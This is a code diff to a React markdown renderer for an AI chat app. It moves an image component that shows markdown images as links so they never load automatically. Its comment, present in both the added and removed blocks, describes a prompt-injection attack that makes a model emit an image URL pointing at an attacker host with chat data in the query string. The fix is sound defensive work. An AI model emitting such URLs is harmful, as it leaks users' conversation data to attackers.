@@ -21,6 +21,40 @@ const LINK_CLASS_NAME =
 // renders as text instead of a second, nested anchor.
 const InsideLinkContext = createContext(false);
 
+type MarkdownImageProps = ComponentPropsWithoutRef<"img">;
+
+// A markdown image is never loaded on its own. Its URL is written by the
+// model, and a prompt injection (a web page, an MCP result, an attached
+// document) could have it emit `![](https://attacker/?d=<chat data>)` — the
+// browser would send the data the moment the reply renders, with no click.
+// The image becomes a link to its URL labelled with its alt text instead,
+// so fetching it is the user's choice. Inside another link, or with a target
+// the sanitizer blanked, only the label is shown.
+const MarkdownImage = ({ src, alt, title }: MarkdownImageProps) => {
+  const isInsideLink = useContext(InsideLinkContext);
+  const href = typeof src === "string" ? src : "";
+  const label = alt || href;
+  if (!href || isInsideLink) {
+    return label ? (
+      <span data-testid="markdown-image" title={title}>
+        {label}
+      </span>
+    ) : null;
+  }
+  return (
+    <a
+      data-testid="markdown-image"
+      className={LINK_CLASS_NAME}
+      href={href}
+      title={title}
+      target="_blank"
+      rel="noopener noreferrer"
+    >
+      {label}
+    </a>
+  );
+};
+
 // Text blocks carry `dir="auto"` so a mixed-language reply reads correctly
 // paragraph by paragraph. Lists and tables resolve once for the container —
 // per-item `dir` would scatter list markers and column alignment. Code is
@@ -131,37 +165,7 @@ const defaultComponents = memoizeMarkdownComponents({
       </a>
     );
   },
-  // A markdown image is never loaded on its own. Its URL is written by the
-  // model, and a prompt injection (a web page, an MCP result, an attached
-  // document) could have it emit `![](https://attacker/?d=<chat data>)` — the
-  // browser would send the data the moment the reply renders, with no click.
-  // The image becomes a link to its URL labelled with its alt text instead,
-  // so fetching it is the user's choice. Inside another link, or with a target
-  // the sanitizer blanked, only the label is shown.
-  img: function Img({ src, alt, title }) {
-    const isInsideLink = useContext(InsideLinkContext);
-    const href = typeof src === "string" ? src : "";
-    const label = alt || href;
-    if (!href || isInsideLink) {
-      return label ? (
-        <span data-testid="markdown-image" title={title}>
-          {label}
-        </span>
-      ) : null;
-    }
-    return (
-      <a
-        data-testid="markdown-image"
-        className={LINK_CLASS_NAME}
-        href={href}
-        title={title}
-        target="_blank"
-        rel="noopener noreferrer"
-      >
-        {label}
-      </a>
-    );
-  },
+  img: MarkdownImage,
   blockquote: ({ className, ...props }) => (
     <blockquote
       dir="auto"
